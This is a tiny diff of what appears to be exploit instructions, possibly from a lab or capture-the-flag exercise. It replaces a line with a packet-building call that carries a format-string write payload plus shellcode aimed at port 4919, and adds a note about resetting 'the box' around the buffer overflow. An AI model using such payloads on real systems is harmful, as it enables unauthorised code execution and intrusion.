@@ -18,3 +18,6 @@ Add a line at 37:
 
 And replace line 39 with:
 - `p = gen_discover_packet(4919, 1, '\x85\xfe%1$*1$x%18x%165$ln' + shellcode_str, '\x85\xfe%18472249x%93$ln', 'ad', 'main')`
+
+## Additional notes:
+Make sure you reset the box before and after running the buffer overflow
